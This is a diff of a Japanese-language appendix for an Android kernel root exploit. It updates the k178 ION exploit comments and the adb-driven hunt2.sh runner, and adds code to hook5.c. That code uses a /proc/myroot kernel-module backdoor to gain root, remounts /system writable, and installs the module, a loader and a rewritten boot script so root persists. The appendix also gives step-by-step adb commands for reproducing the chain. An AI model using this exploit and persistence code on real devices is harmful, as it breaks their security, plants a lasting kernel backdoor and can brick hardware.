@@ -26,25 +26,25 @@
 
 | パス | バイト | 行 | SHA-256（先頭 16 桁） |
 | --- | ---: | ---: | --- |
-| `src/tools/k178.c` | 10851 | 275 | `0d47dace548be739` |
-| `src/tools/hunt2.sh` | 2279 | 61 | `6d7aa6d2304a1952` |
-| `src/tools/k138.c` | 10209 | 259 | `84c3dbb191bf4bc2` |
-| `src/tools/k126.c` | 7546 | 165 | `5bad7ceb1c408455` |
-| `src/tools/k145.c` | 8995 | 233 | `32878a34e4d44d44` |
-| `src/tools/k169.c` | 12177 | 301 | `5f9c46ae4f5199d0` |
-| `src/tools/k37.c` | 4631 | 113 | `f8839a931b0f4a85` |
-| `src/tools/k42.c` | 11708 | 304 | `3f1e01ab07243010` |
-| `src/module/myroot.c` | 4709 | 137 | `a0450127b3ac1cd9` |
-| `src/module/Makefile` | 865 | 26 | `503e6b07527717a0` |
-| `src/tools/rw3.c` | 1879 | 48 | `b25cf023dd6be246` |
-| `src/tools/hook5.c` | 2748 | 65 | `33ea17b3afac18ef` |
-| `src/tools/install_hook.c` | 3115 | 71 | `7c592eea63b0055b` |
-| `src/tools/recov.c` | 2570 | 64 | `f81d15e5abad90b7` |
-| `src/tools/modload.c` | 1426 | 36 | `1a1383a4d4965da8` |
-| `src/tools/chk.c` | 978 | 27 | `89c78eca86800c7c` |
-| `src/tools/lsx.c` | 1258 | 33 | `82de12f68b25a0ea` |
-| `src/tools/gtest.c` | 4672 | 111 | `51893feb2c6f40c9` |
-| `src/tools/broot3.c` | 36935 | 852 | `2c67a1559f0de4b3` |
+| `src/tools/k178.c` | 10587 | 269 | `83d230338e44306f` |
+| `src/tools/hunt2.sh` | 2320 | 60 | `225482bbfb057099` |
+| `src/tools/k138.c` | 10161 | 258 | `34d36dadc535fc43` |
+| `src/tools/k126.c` | 7498 | 164 | `d89a18cfc9bc643d` |
+| `src/tools/k145.c` | 8947 | 232 | `405890a38a7cfa71` |
+| `src/tools/k169.c` | 12129 | 300 | `5e3a371e63c55269` |
+| `src/tools/k37.c` | 4583 | 112 | `06dcdbfe860f000f` |
+| `src/tools/k42.c` | 11660 | 303 | `044f9fb6fc729415` |
+| `src/module/myroot.c` | 4661 | 136 | `748dc2e18b84b0f6` |
+| `src/module/Makefile` | 821 | 25 | `07773cfa619cd363` |
+| `src/tools/rw3.c` | 1831 | 47 | `5d260bf9fac8174d` |
+| `src/tools/hook5.c` | 4036 | 92 | `6f0fa68a3401162a` |
+| `src/tools/install_hook.c` | 3067 | 70 | `d9c05f19c118b14f` |
+| `src/tools/recov.c` | 2501 | 63 | `cb15dd0cf1975469` |
+| `src/tools/modload.c` | 1378 | 35 | `6f0a3b3a2323694c` |
+| `src/tools/chk.c` | 930 | 26 | `ac82494d0ecb1a28` |
+| `src/tools/lsx.c` | 1210 | 32 | `7588a66206876d7a` |
+| `src/tools/gtest.c` | 4624 | 110 | `6303607fb70976cb` |
+| `src/tools/broot3.c` | 36887 | 851 | `209a10a9373ffa63` |
 
 ---
 
@@ -72,15 +72,10 @@
  * that kills the device costs one window and a reboot; the damage does not persist across
  * a reboot, which the last recovery proved (toolbox ran again immediately afterwards).
  *
- * The tests are ordered so that the ones which must fail come first, because a failed probe
- * writes nothing:
- *
- *     gate(n+0) != 0     ssid is 0 or one of our fds   -> reject, nothing written
- *     gate(n+4) != 0     tsid likewise                -> reject, nothing written
- *     gate(n+8) == 0     the word is 4, so it stores at n+12 (avd.allowed)
- *
- * With only fd 4 holding a dma-buf, a zero word fails the gate, so the first two tests
- * reject both zeroes and non-matching values at no cost. Only a genuine 4 costs a write.
+ * One probe per slot: gate(n+8). A miss writes nothing because dma_buf_get fails before
+ * the store; a hit stores at n+12 (avd.allowed). With only fd 4 holding a dma-buf, a zero
+ * word fails the gate, so only a genuine 4 costs a write. Earlier two-step pre-filters
+ * were retired (recorded as #36 in the full story).
  *
  * Usage: k178 <lo> <hi>   both hexadecimal, e.g. k178 4e000000 50000000
  */
@@ -332,7 +327,7 @@ int main(int argc, char **argv)
 
 ```
 
-（10803 バイト / 274 行 / SHA-256 `078c5d845fdeab644f3e3eb292c5450af83bb5d7595ef9829eae2003bb83dce7`）
+（10587 バイト / 269 行 / SHA-256 `83d230338e44306f5cbf8c368b4319d7a671625d1939f58ce796a18aa44b9436`）
 
 ### `src/tools/hunt2.sh`
 
@@ -374,7 +369,7 @@ echo "=== hunt2 $(date) serial=$ADB_SERIAL workdir=$WORKDIR ==="
 wait_dev() {
   for _ in $(seq 1 60); do
     if "${ADB[@]}" devices 2>/dev/null | grep -q "$ADB_SERIAL	device"; then
-      if timeout 8 "${ADB[@]}" exec-out "cat /proc/uptime" </dev/null 2>/dev/null | grep -q .; then
+      if timeout 8 "${ADB[@]}" -s "$ADB_SERIAL" exec-out "cat /proc/uptime" </dev/null 2>/dev/null | grep -q .; then
         return 0
       fi
     fi
@@ -389,11 +384,11 @@ for lo in 42000000 4a000000 52000000 5a000000 62000000 02000000 0a000000 \
   echo "--- window $lo..$hi $(date) ---"
   wait_dev || { echo "no device"; continue; }
   sleep 5
-  "${ADB[@]}" push "$WORKDIR/k178" /data/local/tmp/k178 </dev/null 2>/dev/null
-  "${ADB[@]}" shell "chmod 755 /data/local/tmp/k178" </dev/null 2>/dev/null
-  timeout 300 "${ADB[@]}" shell "cd /data/local/tmp; ./k178 $lo $hi" </dev/null 2>/dev/null
+  "${ADB[@]}" -s "$ADB_SERIAL" push "$WORKDIR/k178" /data/local/tmp/k178 </dev/null 2>/dev/null
+  "${ADB[@]}" -s "$ADB_SERIAL" shell "chmod 755 /data/local/tmp/k178" </dev/null 2>/dev/null
+  timeout 300 "${ADB[@]}" -s "$ADB_SERIAL" shell "cd /data/local/tmp; ./k178 $lo $hi" </dev/null 2>/dev/null
   sleep 2
-  R=$(timeout 20 "${ADB[@]}" exec-out "cat /data/local/tmp/k178.txt" </dev/null 2>/dev/null | grep -a "^RESULT")
+  R=$(timeout 20 "${ADB[@]}" -s "$ADB_SERIAL" exec-out "cat /data/local/tmp/k178.txt" </dev/null 2>/dev/null | grep -a "^RESULT")
   echo "$R"
   case "$R" in *win=1*) echo "*** WIN $lo ***"; exit 0;; esac
 done
@@ -402,7 +397,7 @@ exit 1
 
 ```
 
-（2235 バイト / 60 行 / SHA-256 `d121b24b45c4fca8339a29e420c15f7f347e06b5e3dee952bc713c899a4ed52d`）
+（2320 バイト / 60 行 / SHA-256 `225482bbfb0570997c649841d420fb3e8cfdb887e853253469eaed1210c4e048`）
 
 ## B. プリミティブの実証ツール
 
@@ -2108,6 +2103,25 @@ int main(void){
 static FILE *o;
 static int be_root(void){int f=open("/proc/myroot",O_WRONLY);if(f<0)return -1;
  ssize_t w=write(f,"1",1);close(f);return w==1?0:-1;}
+static int cp(const char *src,const char *dst,mode_t m){
+    int in=open(src,O_RDONLY);
+    if(in<0){fprintf(o,"  %s: %s\n",src,strerror(errno));return -1;}
+    int out=open(dst,O_CREAT|O_TRUNC|O_WRONLY,m);
+    if(out<0){fprintf(o,"  %s: %s\n",dst,strerror(errno));close(in);return -1;}
+    char b[65536]; ssize_t n; long t=0;
+    while((n=read(in,b,sizeof b))>0){ ssize_t off=0;
+        while(off<n){ ssize_t w=write(out,b+off,n-off);
+            if(w<=0){ fprintf(o,"  %s: write: %s\n",dst,strerror(errno));
+                close(in); close(out); return -1; }
+            off+=w; } t+=n; }
+    if(n<0){ fprintf(o,"  %s: read: %s\n",src,strerror(errno));
+        close(in); close(out); return -1; }
+    if(chmod(dst,m)!=0){ fprintf(o,"  %s: chmod: %s\n",dst,strerror(errno));
+        close(in); close(out); return -1; }
+    close(in); close(out);
+    fprintf(o,"  %s -> %s (%ld bytes mode %o)\n",src,dst,t,m&07777);
+    return 0;
+}
 int main(void){
     o=fopen("/data/local/tmp/hook5.txt","w"); if(!o)o=stdout;
     if(be_root()!=0){fprintf(o,"no root\n");fclose(o);return 1;}
@@ -2117,6 +2131,15 @@ int main(void){
     if(mount(NULL,"/system",NULL,MS_REMOUNT,NULL)!=0){
         fprintf(o,"remount: %s\n",strerror(errno));close(b);fclose(o);return 1;}
     fprintf(o,"/system rw\n");
+
+    mkdir("/system/lib/modules",0755);
+    if(cp("/data/local/tmp/myroot.ko","/system/lib/modules/myroot.ko",0644)!=0 ||
+       cp("/data/local/tmp/modload","/system/lib/modules/rootload",0750)!=0){
+        fprintf(o,"copy failed; aborting without hook\n");
+        ioctl(b,BLKROSET,&(int){1});
+        mount(NULL,"/system",NULL,MS_REMOUNT|MS_RDONLY,NULL);
+        close(b); fclose(o); return 1;
+    }
 
     /* keep the original */
     { int in=open("/system/bin/calibinit.sh",O_RDONLY);
@@ -2149,7 +2172,7 @@ int main(void){
 
 ```
 
-（2700 バイト / 64 行 / SHA-256 `1734f9b42a9dd22a3bad22bfd690c15a8a1dd6de86c7558abf4d66596851d912`）
+（4036 バイト / 92 行 / SHA-256 `6f0fa68a3401162ab9b598b61ca08d9769bdd06ad481f9772e1099344b6792ee`）
 
 ### `src/tools/install_hook.c`
 
@@ -2236,9 +2259,9 @@ int main(void){
 recovery / misc による復旧経路の検証。
 
 ```c
-/* Before touching flash, establish that recovery is reachable. Two things decide it:
- * the misc partition's bootloader message (which tells init to enter recovery) and
- * whether the bootloader honours it. So: inspect misc, then read it back unchanged. */
+/* Before touching flash, inspect the misc partition's bootloader message and the
+ * recovery image. Whether the bootloader honours a written boot-recovery command was
+ * not established here: the tool only reads misc back unchanged. */
 #define _GNU_SOURCE
 #include <stdio.h>
 #include <stdlib.h>
@@ -2302,7 +2325,7 @@ int main(void){
 
 ```
 
-（2522 バイト / 63 行 / SHA-256 `e1db31434da4db005420adffaaebd74ff7e86bc15c21cfe669be807959bf05d2`）
+（2501 バイト / 63 行 / SHA-256 `cb15dd0cf1975469f6df42a82d8a58a71edc434fddad0b876ccc12d3cf2ae290`）
 
 ### `src/tools/modload.c`
 
@@ -3447,13 +3470,17 @@ ls -l src/module/myroot.ko        # 156576 bytes
 ```bash
 export ADB_SERIAL="$(adb devices | awk 'NR>1 && $2=="device" {print $1; exit}')"
 
-adb push build/k178 /data/local/tmp/k178
+# k178 は成功時に /data/local/tmp/myroot.ko を読み込むので先に置く
+adb push src/prebuilt/myroot.ko     /data/local/tmp/myroot.ko
+adb push build/k178                 /data/local/tmp/k178
 adb shell "chmod 755 /data/local/tmp/k178"
 adb shell "/data/local/tmp/k178 4e000000 50000000"
+adb shell "echo 1 > /proc/myroot; id"
 
-adb push src/prebuilt/myroot.ko     /data/local/tmp/myroot.ko
+# hook5 は /system/lib/modules へ module と loader をコピーし、calibinit.sh を書く
 adb push build/modload              /data/local/tmp/modload
 adb push build/hook5                /data/local/tmp/hook5
+adb shell "chmod 755 /data/local/tmp/hook5"
 adb shell "/data/local/tmp/hook5"
 
 adb reboot
@@ -3493,12 +3520,15 @@ adb shell "cat /sys/fs/selinux/enforce"
 ## H. この付録の使い方
 
 1. **再現するなら `src/tools/k178.c` から。** 窓は `4e000000 50000000` で始め、
-   当たらなければ `44000000 4f000000`、`4f000000 60000000` の順に広げる。1 窓 1 プロセス。
-   `src/tools/hunt2.sh` はこの順序を自動で回す。
+   当たらなければ `src/tools/hunt2.sh` の順序（`42000000`、`4a000000`、`52000000`、
+   `5a000000`、`62000000`、`02000000`、`0a000000`、`12000000`、`1a000000`、
+   `2a000000`、`32000000`、`3a000000`、`22000000`、`6a000000`、`72000000`）で回す。
+   1 窓は 128 MiB（`0x08000000`）で、各窓は別プロセス。
 2. **`k138.c` を先に走らせないこと。** これは意図的にカーネルメモリを壊す検証で、
    端末がパニックする前提の計器である。読むだけにして、実行はしない。
 3. **`broot3.c` は QEMU 専用。** 実機では `readv` の再確保が安定せず、
    `BINDER_THREAD_EXIT` の番号を直した版でも 5/6 にとどまる。
    実機の最終経路は ION（`k178.c`）である。
-4. **`hook5.c` は `/system` を書き換える。** 実行前に `recov.c` で復旧経路を
-   確認すること。recovery が permissive + root adb であることを実測してある。
+4. **`hook5.c` は `/system` を書き換える。** `recov.c` は `misc` の読み書きが
+   可能なことだけを確認した。`boot-recovery` を書いて再起動してもブートローダは
+   読まず Android が起動するため、`misc` 経由の recovery 遷移は使えない。
